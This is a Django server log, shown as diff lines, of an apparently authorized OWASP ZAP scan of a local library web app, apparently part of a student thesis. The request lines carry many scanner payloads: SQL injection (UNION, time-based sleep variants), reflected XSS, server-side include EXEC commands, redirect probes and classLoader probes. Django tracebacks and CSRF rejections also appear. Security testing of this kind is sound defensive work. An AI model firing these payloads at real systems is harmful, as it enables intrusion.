+[mascarado] "GET /livros/?q=https%3A%2F%2F4914793364434406529%252eowasp%252eorg HTTP/1.1" 200 3956
+[mascarado] "GET /senha/redefinir HTTP/1.1" 301 0
+[mascarado] "GET /senha/redefinir/concluido HTTP/1.1" 301 0
+[mascarado] "GET /livros/?q=5%3BURL%3D%27https%3A%2F%2F4914793364434406529.owasp.org%27 HTTP/1.1" 200 3970
+[mascarado] "GET /senha/redefinir/enviado HTTP/1.1" 301 0
+[mascarado] "GET /livros/?q=URL%3D%27http%3A%2F%2F4914793364434406529.owasp.org%27 HTTP/1.1" 200 3967
+[mascarado] "GET /livros/?q=https%3A%2F%2F4914793364434406529.owasp.org%2F%3FZAP HTTP/1.1" 200 3957
+[mascarado] "GET /livros/?q=5%3BURL%3D%27https%3A%2F%2F4914793364434406529.owasp.org%2F%3FZAP%27 HTTP/1.1" 200 3975
+[mascarado] "GET /livros/?q=https%3A%2F%2F%5C4914793364434406529.owasp.org HTTP/1.1" 200 3953
+[mascarado] "GET /livros/?q=http%3A%2F%2F%5C4914793364434406529.owasp.org HTTP/1.1" 200 3952
+Not Found: /devolver
+[mascarado] "GET /devolver HTTP/1.1" 404 3811
+Not Found: /editar
+[mascarado] "GET /editar HTTP/1.1" 404 3805
+[mascarado] "GET /livros/?q=%3C%21--%23EXEC+cmd%3D%22ls+%2F%22--%3E HTTP/1.1" 200 3954
+Not Found: /excluir
+[mascarado] "GET /excluir HTTP/1.1" 404 3808
+[mascarado] "GET /login HTTP/1.1" 301 0
+[mascarado] "GET /livros/?q=%22%3E%3C%21--%23EXEC+cmd%3D%22ls+%2F%22--%3E%3C HTTP/1.1" 200 3968
+Not Found: /senha
+[mascarado] "GET /senha HTTP/1.1" 404 3802
+[mascarado] "GET /senha/redefinir HTTP/1.1" 301 0
+[mascarado] "GET /livros/?q=%3C%21--%23EXEC+cmd%3D%22dir+%5C%22--%3E HTTP/1.1" 200 3955
+[mascarado] "GET /senha/redefinir/concluido HTTP/1.1" 301 0
+[mascarado] "GET /senha/redefinir/enviado HTTP/1.1" 301 0
+[mascarado] "GET /livros/?q=%22%3E%3C%21--%23EXEC+cmd%3D%22dir+%5C%22--%3E%3C HTTP/1.1" 200 3969
+Not Found: /devolver
+[mascarado] "GET /devolver HTTP/1.1" 404 3811
+Not Found: /editar
+[mascarado] "GET /livros/?q=0W45pz4p HTTP/1.1" 200 3923
+[mascarado] "GET /editar HTTP/1.1" 404 3805
+Not Found: /excluir
+[mascarado] "GET /excluir HTTP/1.1" 404 3808
+[mascarado] "GET /livros/?q=%22%3E%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E HTTP/1.1" 200 3963
+[mascarado] "GET /login HTTP/1.1" 301 0
+Not Found: /senha
+[mascarado] "GET /senha HTTP/1.1" 404 3802
+[mascarado] "GET /livros/?q=%22%3E%00%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E HTTP/1.1" 200 3964
+[mascarado] "GET /senha/redefinir HTTP/1.1" 301 0
+[mascarado] "GET /senha/redefinir/concluido HTTP/1.1" 301 0
+[mascarado] "GET /senha/redefinir/enviado HTTP/1.1" 301 0
+[mascarado] "GET /livros/?q=%22%3E%3Cimg+src%3Dx+onerror%3Dprompt%28%29%3E HTTP/1.1" 200 3959
+[mascarado] "GET /livros/?q=%22+onMouseOver%3D%22alert%281%29%3B HTTP/1.1" 200 3949
+Not Found: /devolver
+[mascarado] "GET /devolver HTTP/1.1" 404 3811
+Not Found: /editar
+[mascarado] "GET /editar HTTP/1.1" 404 3805
+[mascarado] "GET /livros/?q=zApPX0sS HTTP/1.1" 200 3923
+Not Found: /excluir
+[mascarado] "GET /excluir HTTP/1.1" 404 3808
+[mascarado] "GET /login HTTP/1.1" 301 0
+Not Found: /senha
+[mascarado] "GET /senha HTTP/1.1" 404 3802
+[mascarado] "GET /senha/redefinir HTTP/1.1" 301 0
+[mascarado] "GET /senha/redefinir/concluido HTTP/1.1" 301 0
+[mascarado] "GET /senha/redefinir/enviado HTTP/1.1" 301 0
+[mascarado] "GET /senha/redefinir/ HTTP/1.1" 200 3788
+[mascarado] "GET /senha/redefinir/enviado/ HTTP/1.1" 200 3583
+[mascarado] "GET /login/ HTTP/1.1" 200 4015
+Forbidden: /livros/novo/
+[mascarado] "GET /livros/novo/ HTTP/1.1" 403 43
+Forbidden: /livros/emprestimos/novo/
+[mascarado] "GET /senha/redefinir/concluido/ HTTP/1.1" 200 3411
+Forbidden: /livros/emprestimos/1/devolver/
+[mascarado] "GET /livros/emprestimos/novo/ HTTP/1.1" 403 43
+Not Found: /excluir/
+[mascarado] "GET /excluir/ HTTP/1.1" 404 3811
+Not Found: /livros/1
+[mascarado] "GET /livros HTTP/1.1" 301 0
+[mascarado] "GET /livros/emprestimos/1/devolver/ HTTP/1.1" 403 43
+[mascarado] "GET /livros/1 HTTP/1.1" 404 5605
+Forbidden: /livros/1/excluir/
+[mascarado] "GET /livros/1/editar HTTP/1.1" 301 0
+[mascarado] "GET /livros/emprestimos/ HTTP/1.1" 200 3980
+[mascarado] "GET /livros/1/excluir/ HTTP/1.1" 403 43
+Forbidden: /livros/1/editar/
+[mascarado] "GET /livros/1/editar/ HTTP/1.1" 403 43
+[mascarado] "GET /livros/?q=ZAP HTTP/1.1" 200 3918
+[mascarado] "GET /senha/redefinir HTTP/1.1" 301 0
+[mascarado] "GET /senha/redefinir/concluido HTTP/1.1" 301 0
+[mascarado] "GET /livros/ HTTP/1.1" 200 4307
+[mascarado] "GET /senha/redefinir HTTP/1.1" 301 0
+[mascarado] "GET /senha/redefinir/enviado HTTP/1.1" 301 0
+[mascarado] "GET /senha/redefinir/concluido HTTP/1.1" 301 0
+Not Found: /sitemap.xml
+[mascarado] "GET /senha/redefinir/enviado HTTP/1.1" 301 0
+[mascarado] "GET /sitemap.xml HTTP/1.1" 404 3820
+Not Found: /devolver
+[mascarado] "GET /devolver HTTP/1.1" 404 3811
+Not Found: /editar
+[mascarado] "GET /editar HTTP/1.1" 404 3805
+Not Found: /excluir
+[mascarado] "GET /excluir HTTP/1.1" 404 3808
+[mascarado] "GET /login HTTP/1.1" 301 0
+Not Found: /senha
+[mascarado] "GET /senha HTTP/1.1" 404 3802
+[mascarado] "GET /senha/redefinir HTTP/1.1" 301 0
+[mascarado] "GET /senha/redefinir/concluido HTTP/1.1" 301 0
+[mascarado] "GET /senha/redefinir/enviado HTTP/1.1" 301 0
+Not Found: /devolver
+[mascarado] "GET /devolver HTTP/1.1" 404 3811
+Not Found: /editar
+[mascarado] "GET /editar HTTP/1.1" 404 3805
+Not Found: /excluir
+[mascarado] "GET /excluir HTTP/1.1" 404 3808
+[mascarado] "GET /livros/?q=%27 HTTP/1.1" 200 3921
+[mascarado] "GET /login HTTP/1.1" 301 0
+Not Found: /senha
+[mascarado] "GET /senha HTTP/1.1" 404 3802
+[mascarado] "GET /senha/redefinir HTTP/1.1" 301 0
+[mascarado] "GET /livros/?q=ZAP%27 HTTP/1.1" 200 3924
+[mascarado] "GET /senha/redefinir/concluido HTTP/1.1" 301 0
+[mascarado] "GET /senha/redefinir/enviado HTTP/1.1" 301 0
+[mascarado] "GET /livros/?q=%22 HTTP/1.1" 200 3921
+[mascarado] "GET /livros/?q=ZAP%22 HTTP/1.1" 200 3924
+[mascarado] "GET /livros/?q=%3B HTTP/1.1" 200 3916
+[mascarado] "GET /livros/?q=ZAP%3B HTTP/1.1" 200 3919
+[mascarado] "GET /livros/?q=%27%28 HTTP/1.1" 200 3922
+[mascarado] "GET /livros/?q=ZAP%27%28 HTTP/1.1" 200 3925
+[mascarado] "GET /livros/?q=ZAP HTTP/1.1" 200 3918
+[mascarado] "GET /livros/?q=ZAP HTTP/1.1" 200 3918
+[mascarado] "GET /livros/?q=ZAP+AND+1%3D1+--+ HTTP/1.1" 200 3929
+[mascarado] "GET /livros/?q=ZAP%27+AND+%271%27%3D%271%27+--+ HTTP/1.1" 200 3959
+[mascarado] "GET /livros/?q=ZAP%22+AND+%221%22%3D%221%22+--+ HTTP/1.1" 200 3959
+[mascarado] "GET /livros/?q=ZAP+AND+1%3D1 HTTP/1.1" 200 3926
+[mascarado] "GET /livros/?q=ZAP%27+AND+%271%27%3D%271 HTTP/1.1" 200 3950
+[mascarado] "GET /livros/?q=ZAP%22+AND+%221%22%3D%221 HTTP/1.1" 200 3950
+[mascarado] "GET /livros/?q=ZAP+UNION+ALL+select+NULL+--+ HTTP/1.1" 200 3943
+[mascarado] "GET /livros/?q=ZAP%27+UNION+ALL+select+NULL+--+ HTTP/1.1" 200 3949
+[mascarado] "GET /livros/?q=ZAP%22+UNION+ALL+select+NULL+--+ HTTP/1.1" 200 3949
+[mascarado] "GET /livros/?q=ZAP%29+UNION+ALL+select+NULL+--+ HTTP/1.1" 200 3944
+[mascarado] "GET /livros/?q=ZAP%27%29+UNION+ALL+select+NULL+--+ HTTP/1.1" 200 3950
+[mascarado] "GET /livros/?q=ZAP HTTP/1.1" 200 3918
+Not Found: /devolver
+[mascarado] "GET /devolver HTTP/1.1" 404 3811
+Not Found: /editar
+[mascarado] "GET /editar HTTP/1.1" 404 3805
+[mascarado] "GET /livros/?q=ZAP+%2F+sleep%2815%29+ HTTP/1.1" 200 3930
+Not Found: /excluir
+[mascarado] "GET /excluir HTTP/1.1" 404 3808
+[mascarado] "GET /livros/?q=ZAP%27+%2F+sleep%2815%29+%2F+%27 HTTP/1.1" 200 3945
+[mascarado] "GET /login HTTP/1.1" 301 0
+Not Found: /senha
+[mascarado] "GET /livros/?q=ZAP%22+%2F+sleep%2815%29+%2F+%22 HTTP/1.1" 200 3945
+[mascarado] "GET /senha HTTP/1.1" 404 3802
+[mascarado] "GET /senha/redefinir HTTP/1.1" 301 0
+[mascarado] "GET /livros/?q=ZAP+and+0+in+%28select+sleep%2815%29+%29+--+ HTTP/1.1" 200 3950
+[mascarado] "GET /senha/redefinir/concluido HTTP/1.1" 301 0
+[mascarado] "GET /senha/redefinir/enviado HTTP/1.1" 301 0
+[mascarado] "GET /livros/?q=ZAP%27+and+0+in+%28select+sleep%2815%29+%29+--+ HTTP/1.1" 200 3956
+[mascarado] "GET /livros/?q=ZAP%22+and+0+in+%28select+sleep%2815%29+%29+--+ HTTP/1.1" 200 3956
+[mascarado] "GET /livros/?q=ZAP+where+0+in+%28select+sleep%2815%29+%29+--+ HTTP/1.1" 200 3952
+[mascarado] "GET /livros/?q=ZAP%27+where+0+in+%28select+sleep%2815%29+%29+--+ HTTP/1.1" 200 3958
+[mascarado] "GET /livros/?q=ZAP%22+where+0+in+%28select+sleep%2815%29+%29+--+ HTTP/1.1" 200 3958
+[mascarado] "GET /livros/?q=ZAP+or+0+in+%28select+sleep%2815%29+%29+--+ HTTP/1.1" 200 3949
+Not Found: /devolver
+[mascarado] "GET /livros/?q=%3B+select+%22java.lang.Thread.sleep%22%2815000%29+from+INFORMATION_SCHEMA.SYSTEM_COLUMNS+where+TABLE_NAME+%3D+%27SYSTEM_COLUMNS%27+and+COLUMN_NAME+%3D+%27TABLE_NAME%27+--+ HTTP/1.1" 200 4094
+[mascarado] "GET /devolver HTTP/1.1" 404 3811
+Not Found: /editar
+[mascarado] "GET /editar HTTP/1.1" 404 3805
+Not Found: /excluir
+[mascarado] "GET /excluir HTTP/1.1" 404 3808
+[mascarado] "GET /livros/?q=%27%3B+select+%22java.lang.Thread.sleep%22%2815000%29+from+INFORMATION_SCHEMA.SYSTEM_COLUMNS+where+TABLE_NAME+%3D+%27SYSTEM_COLUMNS%27+and+COLUMN_NAME+%3D+%27TABLE_NAME%27+--+ HTTP/1.1" 200 4100
+[mascarado] "GET /login HTTP/1.1" 301 0
+[mascarado] "GET /livros/?q=%22%3B+select+%22java.lang.Thread.sleep%22%2815000%29+from+INFORMATION_SCHEMA.SYSTEM_COLUMNS+where+TABLE_NAME+%3D+%27SYSTEM_COLUMNS%27+and+COLUMN_NAME+%3D+%27TABLE_NAME%27+--+ HTTP/1.1" 200 4100
+Not Found: /senha
+[mascarado] "GET /senha HTTP/1.1" 404 3802
+[mascarado] "GET /senha/redefinir HTTP/1.1" 301 0
+[mascarado] "GET /livros/?q=%29%3B+select+%22java.lang.Thread.sleep%22%2815000%29+from+INFORMATION_SCHEMA.SYSTEM_COLUMNS+where+TABLE_NAME+%3D+%27SYSTEM_COLUMNS%27+and+COLUMN_NAME+%3D+%27TABLE_NAME%27+--+ HTTP/1.1" 200 4095
+[mascarado] "GET /senha/redefinir/concluido HTTP/1.1" 301 0
+[mascarado] "GET /livros/?q=%22java.lang.Thread.sleep%22%2815000%29 HTTP/1.1" 200 3956
+[mascarado] "GET /senha/redefinir/enviado HTTP/1.1" 301 0
+[mascarado] "GET /livros/?q=ZAP+%2F+%22java.lang.Thread.sleep%22%2815000%29+ HTTP/1.1" 200 3962
+[mascarado] "GET /livros/?q=ZAP%27+%2F+%22java.lang.Thread.sleep%22%2815000%29+%2F+%27 HTTP/1.1" 200 3977
+[mascarado] "GET /livros/?q=ZAP%22+%2F+%22java.lang.Thread.sleep%22%2815000%29+%2F+%22 HTTP/1.1" 200 3977
+[mascarado] "GET /livros/?q=ZAP+and+exists+%28+select+%22java.lang.Thread.sleep%22%2815000%29+from+INFORMATION_SCHEMA.SYSTEM_COLUMNS+where+TABLE_NAME+%3D+%27SYSTEM_COLUMNS%27+and+COLUMN_NAME+%3D+%27TABLE_NAME%27%29+--+ HTTP/1.1" 200 4110
+[mascarado] "GET /livros/?q=ZAP%27+and+exists+%28+select+%22java.lang.Thread.sleep%22%2815000%29+from+INFORMATION_SCHEMA.SYSTEM_COLUMNS+where+TABLE_NAME+%3D+%27SYSTEM_COLUMNS%27+and+COLUMN_NAME+%3D+%27TABLE_NAME%27%29+--+ HTTP/1.1" 200 4116
+Not Found: /devolver
+[mascarado] "GET /devolver HTTP/1.1" 404 3811
+[mascarado] "GET /livros/?q=%28DBMS_SESSION.SLEEP%2815%29%29 HTTP/1.1" 200 3939
+Not Found: /editar
+[mascarado] "GET /editar HTTP/1.1" 404 3805
+Not Found: /excluir
+[mascarado] "GET /excluir HTTP/1.1" 404 3808
+[mascarado] "GET /livros/?q=ZAP+%2F+%28DBMS_SESSION.SLEEP%2815%29%29+ HTTP/1.1" 200 3945
+[mascarado] "GET /login HTTP/1.1" 301 0
+[mascarado] "GET /livros/?q=ZAP%27+%2F+%28DBMS_SESSION.SLEEP%2815%29%29+%2F+%27 HTTP/1.1" 200 3960
+Not Found: /senha
+[mascarado] "GET /senha HTTP/1.1" 404 3802
+[mascarado] "GET /senha/redefinir HTTP/1.1" 301 0
+[mascarado] "GET /livros/?q=ZAP%22+%2F+%28DBMS_SESSION.SLEEP%2815%29%29+%2F+%22 HTTP/1.1" 200 3960
+[mascarado] "GET /senha/redefinir/concluido HTTP/1.1" 301 0
+[mascarado] "GET /livros/?q=ZAP+and+exists+%28DBMS_SESSION.SLEEP%2815%29%29+--+ HTTP/1.1" 200 3957
+[mascarado] "GET /senha/redefinir/enviado HTTP/1.1" 301 0
+Not Found: /devolver
+[mascarado] "GET /devolver HTTP/1.1" 404 3811
+Not Found: /editar
+[mascarado] "GET /editar HTTP/1.1" 404 3805
+[mascarado] "GET /livros/?q=case+when+cast%28pg_sleep%2815.0%29+as+varchar%29+%3E+%27%27+then+0+else+1+end HTTP/1.1" 200 3992
+Not Found: /excluir
+[mascarado] "GET /excluir HTTP/1.1" 404 3808
+[mascarado] "GET /livros/?q=case+when+cast%28pg_sleep%2815.0%29+as+varchar%29+%3E+%27%27+then+0+else+1+end+--+ HTTP/1.1" 200 3995
+[mascarado] "GET /login HTTP/1.1" 301 0
+[mascarado] "GET /livros/?q=%27case+when+cast%28pg_sleep%2815.0%29+as+varchar%29+%3E+%27%27+then+0+else+1+end+--+ HTTP/1.1" 200 4001
+Not Found: /senha
+[mascarado] "GET /senha HTTP/1.1" 404 3802
+[mascarado] "GET /senha/redefinir HTTP/1.1" 301 0
+[mascarado] "GET /livros/?q=%22case+when+cast%28pg_sleep%2815.0%29+as+varchar%29+%3E+%27%27+then+0+else+1+end+--+ HTTP/1.1" 200 4001
+[mascarado] "GET /senha/redefinir/concluido HTTP/1.1" 301 0
+[mascarado] "GET /senha/redefinir/enviado HTTP/1.1" 301 0
+[mascarado] "GET /livros/?q=ZAP+%2F+case+when+cast%28pg_sleep%2815.0%29+as+varchar%29+%3E+%27%27+then+0+else+1+end+ HTTP/1.1" 200 3998
+Not Found: /devolver
+[mascarado] "GET /devolver HTTP/1.1" 404 3811
+[mascarado] "GET /livros/?q=ZAP HTTP/1.1" 200 3918
+Not Found: /editar
+[mascarado] "GET /editar HTTP/1.1" 404 3805
+Not Found: /excluir
+[mascarado] "GET /excluir HTTP/1.1" 404 3808
+[mascarado] "GET /livros/?q=ZAP HTTP/1.1" 200 3918
+[mascarado] "GET /login HTTP/1.1" 301 0
+[mascarado] "GET /livros/?q=case+randomblob%28100000%29+when+not+null+then+1+else+1+end+ HTTP/1.1" 200 3970
+Not Found: /senha
+[mascarado] "GET /senha HTTP/1.1" 404 3802
+[mascarado] "GET /livros/?q=case+randomblob%281000000%29+when+not+null+then+1+else+1+end+ HTTP/1.1" 200 3971
+[mascarado] "GET /senha/redefinir HTTP/1.1" 301 0
+[mascarado] "GET /livros/?q=case+randomblob%2810000000%29+when+not+null+then+1+else+1+end+ HTTP/1.1" 200 3972
+[mascarado] "GET /senha/redefinir/concluido HTTP/1.1" 301 0
+[mascarado] "GET /livros/?q=case+randomblob%28100000000%29+when+not+null+then+1+else+1+end+ HTTP/1.1" 200 3973
+[mascarado] "GET /senha/redefinir/enviado HTTP/1.1" 301 0
+[mascarado] "GET /livros/?q=case+randomblob%281000000000%29+when+not+null+then+1+else+1+end+ HTTP/1.1" 200 3974
+Not Found: /devolver
+[mascarado] "GET /devolver HTTP/1.1" 404 3811
+Not Found: /editar
+[mascarado] "GET /editar HTTP/1.1" 404 3805
+Not Found: /excluir
+[mascarado] "GET /excluir HTTP/1.1" 404 3808
+Not Found: /devolver
+[mascarado] "GET /devolver HTTP/1.1" 404 3811
+[mascarado] "GET /livros/?q=ZAP+WAITFOR+DELAY+%270%3A0%3A15%27+--+ HTTP/1.1" 200 3954
+Not Found: /editar
+[mascarado] "GET /editar HTTP/1.1" 404 3805
+Not Found: /excluir
+[mascarado] "GET /excluir HTTP/1.1" 404 3808
+[mascarado] "GET /livros/?q=ZAP%27+WAITFOR+DELAY+%270%3A0%3A15%27+--+ HTTP/1.1" 200 3960
+[mascarado] "GET /login HTTP/1.1" 301 0
+[mascarado] "GET /livros/?q=ZAP%22+WAITFOR+DELAY+%270%3A0%3A15%27+--+ HTTP/1.1" 200 3960
+Not Found: /senha
+[mascarado] "GET /senha HTTP/1.1" 404 3802
+[mascarado] "GET /senha/redefinir HTTP/1.1" 301 0
+[mascarado] "GET /livros/?q=ZAP%29+WAITFOR+DELAY+%270%3A0%3A15%27+--+ HTTP/1.1" 200 3955
+[mascarado] "GET /senha/redefinir/concluido HTTP/1.1" 301 0
+[mascarado] "GET /senha/redefinir/enviado HTTP/1.1" 301 0
+[mascarado] "GET /livros/?q=ZAP%29+%27+WAITFOR+DELAY+%270%3A0%3A15%27+--+ HTTP/1.1" 200 3962
+[mascarado] "GET /livros/?q=ZAP%29+%22+WAITFOR+DELAY+%270%3A0%3A15%27+--+ HTTP/1.1" 200 3962
+[mascarado] "GET /livros/?q=ZAP%29%29+WAITFOR+DELAY+%270%3A0%3A15%27+--+ HTTP/1.1" 200 3956
+[mascarado] "GET /livros/?q=ZAP%29%29+%27+WAITFOR+DELAY+%270%3A0%3A15%27+--+ HTTP/1.1" 200 3963
+[mascarado] "GET /livros/?q=ZAP%29%29+%22+WAITFOR+DELAY+%270%3A0%3A15%27+--+ HTTP/1.1" 200 3963
+[mascarado] "GET /livros/?q=ZAP%29+WAITFOR+DELAY+%270%3A0%3A15%27+%28 HTTP/1.1" 200 3954
+[mascarado] "GET /senha/redefinir/enviado/?class.module.classLoader.DefaultAssertionStatus=nonsense HTTP/1.1" 200 3583
+[mascarado] "GET /senha/redefinir/?class.module.classLoader.DefaultAssertionStatus=nonsense HTTP/1.1" 200 3788
+[mascarado] "GET /login/?class.module.classLoader.DefaultAssertionStatus=nonsense HTTP/1.1" 200 4015
+Not Found: /editar/
+[mascarado] "GET /senha/redefinir/concluido/?class.module.classLoader.DefaultAssertionStatus=nonsense HTTP/1.1" 200 3411
+Not Found: /devolver/
+Forbidden (CSRF token missing.): /senha/redefinir/enviado/
+Not Found: /excluir/
+[mascarado] "GET /editar/?class.module.classLoader.DefaultAssertionStatus=nonsense HTTP/1.1" 404 3865
+Forbidden: /livros/emprestimos/1/devolver/
+[mascarado] "POST /senha/redefinir/enviado/ HTTP/1.1" 403 2492
+Forbidden: /livros/novo/
+[mascarado] "GET /devolver/?class.module.classLoader.DefaultAssertionStatus=nonsense HTTP/1.1" 404 3871
+Not Found: /editar/
+[mascarado] "GET /excluir/?class.module.classLoader.DefaultAssertionStatus=nonsense HTTP/1.1" 404 3868
+Forbidden: /livros/1/editar/
+Not Found: /devolver/
+[mascarado] "GET /livros/emprestimos/1/devolver/?class.module.classLoader.DefaultAssertionStatus=nonsense HTTP/1.1" 403 43
+Forbidden: /livros/emprestimos/novo/
+Not Found: /excluir/
+[mascarado] "GET /livros/novo/?class.module.classLoader.DefaultAssertionStatus=nonsense HTTP/1.1" 403 43
+Forbidden (CSRF token missing.): /senha/redefinir/
+[mascarado] "POST /editar/ HTTP/1.1" 404 3809
+Forbidden (CSRF token missing.): /login/
+[mascarado] "GET /livros/1/editar/?class.module.classLoader.DefaultAssertionStatus=nonsense HTTP/1.1" 403 43
+[mascarado] "GET /livros/emprestimos/novo/?class.module.classLoader.DefaultAssertionStatus=nonsense HTTP/1.1" 403 43
+[mascarado] "POST /devolver/ HTTP/1.1" 404 3815
+Forbidden (CSRF token missing.): /livros/emprestimos/1/devolver/
+[mascarado] "POST /excluir/ HTTP/1.1" 404 3812
+[mascarado] "POST /login/ HTTP/1.1" 403 2492
+[mascarado] "POST /senha/redefinir/ HTTP/1.1" 403 2492
+Forbidden (CSRF token missing.): /senha/redefinir/concluido/
+[mascarado] "GET /livros/?q=ZAP&class.module.classLoader.DefaultAssertionStatus=nonsense HTTP/1.1" 200 3918
+[mascarado] "POST /livros/emprestimos/1/devolver/ HTTP/1.1" 403 2492
+Forbidden (CSRF token missing.): /livros/novo/
+[mascarado] "GET /livros/?class.module.classLoader.DefaultAssertionStatus=nonsense HTTP/1.1" 200 4307
+[mascarado] "POST /senha/redefinir/concluido/ HTTP/1.1" 403 2492
+[mascarado] "POST /livros/novo/ HTTP/1.1" 403 2492
+Forbidden (CSRF token missing.): /livros/
+[mascarado] "GET /livros/emprestimos/?class.module.classLoader.DefaultAssertionStatus=nonsense HTTP/1.1" 200 3980
+Forbidden (CSRF token missing.): /livros/
+[mascarado] "POST /livros/ HTTP/1.1" 403 2492
+Forbidden (CSRF token missing.): /livros/1/editar/
+Forbidden (CSRF token missing.): /livros/emprestimos/novo/
+[mascarado] "POST /livros/1/editar/ HTTP/1.1" 403 2492
+[mascarado] "POST /livros/?q=ZAP HTTP/1.1" 403 2492
+Forbidden (CSRF token missing.): /livros/emprestimos/
+[mascarado] "POST /livros/emprestimos/novo/ HTTP/1.1" 403 2492
+[mascarado] "POST /livros/emprestimos/ HTTP/1.1" 403 2492
+Internal Server Error: /livros
+Traceback (most recent call last):
+  File "C:\Users\anaju\Documents\Documentos\TCC_anajuliavpac\chatgpt\P3\biblioteca_online\.venv\Lib\site-packages\django\core\handlers\exception.py", line 55, in inner
+    response = get_response(request)
+               ^^^^^^^^^^^^^^^^^^^^^
+  File "C:\Users\anaju\Documents\Documentos\TCC_anajuliavpac\chatgpt\P3\biblioteca_online\.venv\Lib\site-packages\django\utils\deprecation.py", line 122, in __call__
+    response = self.process_response(request, response)
+               ^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^
+  File "C:\Users\anaju\Documents\Documentos\TCC_anajuliavpac\chatgpt\P3\biblioteca_online\.venv\Lib\site-packages\django\middleware\common.py", line 108, in process_response
+    return self.response_redirect_class(self.get_full_path_with_slash(request))
+                                        ^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^
+  File "C:\Users\anaju\Documents\Documentos\TCC_anajuliavpac\chatgpt\P3\biblioteca_online\.venv\Lib\site-packages\django\middleware\common.py", line 87, in get_full_path_with_slash
+    raise RuntimeError(
+RuntimeError: You called this URL via POST, but the URL doesn't end in a slash and you have APPEND_SLASH set. Django can't redirect to the slash URL while maintaining POST data. Change your form to point to 127.0.0.1:8000/livros/ (note the trailing slash), or set APPEND_SLASH=False in your Django settings.
+[mascarado] "POST /livros HTTP/1.1" 500 79807
+Internal Server Error: /livros/1/editar
+Traceback (most recent call last):
+  File "C:\Users\anaju\Documents\Documentos\TCC_anajuliavpac\chatgpt\P3\biblioteca_online\.venv\Lib\site-packages\django\core\handlers\exception.py", line 55, in inner
+    response = get_response(request)
+               ^^^^^^^^^^^^^^^^^^^^^
+  File "C:\Users\anaju\Documents\Documentos\TCC_anajuliavpac\chatgpt\P3\biblioteca_online\.venv\Lib\site-packages\django\utils\deprecation.py", line 122, in __call__
+    response = self.process_response(request, response)
+               ^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^
+  File "C:\Users\anaju\Documents\Documentos\TCC_anajuliavpac\chatgpt\P3\biblioteca_online\.venv\Lib\site-packages\django\middleware\common.py", line 108, in process_response
+    return self.response_redirect_class(self.get_full_path_with_slash(request))
+                                        ^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^
+  File "C:\Users\anaju\Documents\Documentos\TCC_anajuliavpac\chatgpt\P3\biblioteca_online\.venv\Lib\site-packages\django\middleware\common.py", line 87, in get_full_path_with_slash
+    raise RuntimeError(
+RuntimeError: You called this URL via POST, but the URL doesn't end in a slash and you have APPEND_SLASH set. Django can't redirect to the slash URL while maintaining POST data. Change your form to point to 127.0.0.1:8000/livros/1/editar/ (note the trailing slash), or set APPEND_SLASH=False in your Django settings.
+[mascarado] "POST /livros/1/editar HTTP/1.1" 500 79951
+Not Found: /livros/emprestimos/1
+[mascarado] "GET /livros/emprestimos/novo?class.module.classLoader.DefaultAssertionStatus=nonsense HTTP/1.1" 301 0
+[mascarado] "GET /livros/novo?class.module.classLoader.DefaultAssertionStatus=nonsense HTTP/1.1" 301 0
+[mascarado] "GET /livros/emprestimos/1?class.module.classLoader.DefaultAssertionStatus=nonsense HTTP/1.1" 404 5698
+[mascarado] "GET /login HTTP/1.1" 301 0
+[mascarado] "GET /livros/emprestimos/1/devolver?class.module.classLoader.DefaultAssertionStatus=nonsense HTTP/1.1" 301 0
+[mascarado] "GET /login?class.module.classLoader.DefaultAssertionStatus=nonsense HTTP/1.1" 301 0
+Not Found: /senha
+Not Found: /livros/emprestimos/1
+Not Found: /robots.txt
+[mascarado] "GET /senha HTTP/1.1" 404 3802
+[mascarado] "POST /livros/emprestimos/1 HTTP/1.1" 404 5642
+[mascarado] "GET /robots.txt?class.module.classLoader.DefaultAssertionStatus=nonsense HTTP/1.1" 404 3874
+Forbidden: /livros/emprestimos/novo/
+[mascarado] "GET /senha/redefinir HTTP/1.1" 301 0
+Not Found: /senha
+Not Found: /robots.txt
+Forbidden: /livros/novo/
+[mascarado] "GET /senha?class.module.classLoader.DefaultAssertionStatus=nonsense HTTP/1.1" 404 3859
+[mascarado] "GET /livros/emprestimos/novo/?class.module.classLoader.DefaultAssertionStatus=nonsense HTTP/1.1" 403 43
+[mascarado] "POST /robots.txt HTTP/1.1" 404 3818
+[mascarado] "GET /livros/novo/?class.module.classLoader.DefaultAssertionStatus=nonsense HTTP/1.1" 403 43
+Forbidden: /livros/emprestimos/1/devolver/
+[mascarado] "GET /senha/redefinir?class.module.classLoader.DefaultAssertionStatus=nonsense HTTP/1.1" 301 0
+Not Found: /senha
+[mascarado] "GET /livros/emprestimos/1/devolver/?class.module.classLoader.DefaultAssertionStatus=nonsense HTTP/1.1" 403 43
+[mascarado] "GET /login/?class.module.classLoader.DefaultAssertionStatus=nonsense HTTP/1.1" 200 4015
+[mascarado] "GET /senha/redefinir/concluido HTTP/1.1" 301 0
+[mascarado] "POST /senha HTTP/1.1" 404 3803
+[mascarado] "GET /senha/redefinir/enviado HTTP/1.1" 301 0
+[mascarado] "GET /senha/redefinir/concluido?class.module.classLoader.DefaultAssertionStatus=nonsense HTTP/1.1" 301 0
+Not Found: /sitemap.xml
+[mascarado] "GET /senha/redefinir/?class.module.classLoader.DefaultAssertionStatus=nonsense HTTP/1.1" 200 3788
+[mascarado] "GET /sitemap.xml?class.module.classLoader.DefaultAssertionStatus=nonsense HTTP/1.1" 404 3877
+[mascarado] "GET /senha/redefinir/enviado?class.module.classLoader.DefaultAssertionStatus=nonsense HTTP/1.1" 301 0
+Not Found: /sitemap.xml
+[mascarado] "POST /sitemap.xml HTTP/1.1" 404 3821
+Internal Server Error: /livros/novo
+Traceback (most recent call last):
+  File "C:\Users\anaju\Documents\Documentos\TCC_anajuliavpac\chatgpt\P3\biblioteca_online\.venv\Lib\site-packages\django\core\handlers\exception.py", line 55, in inner
+    response = get_response(request)
+               ^^^^^^^^^^^^^^^^^^^^^
+  File "C:\Users\anaju\Documents\Documentos\TCC_anajuliavpac\chatgpt\P3\biblioteca_online\.venv\Lib\site-packages\django\utils\deprecation.py", line 122, in __call__
+    response = self.process_response(request, response)
+               ^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^
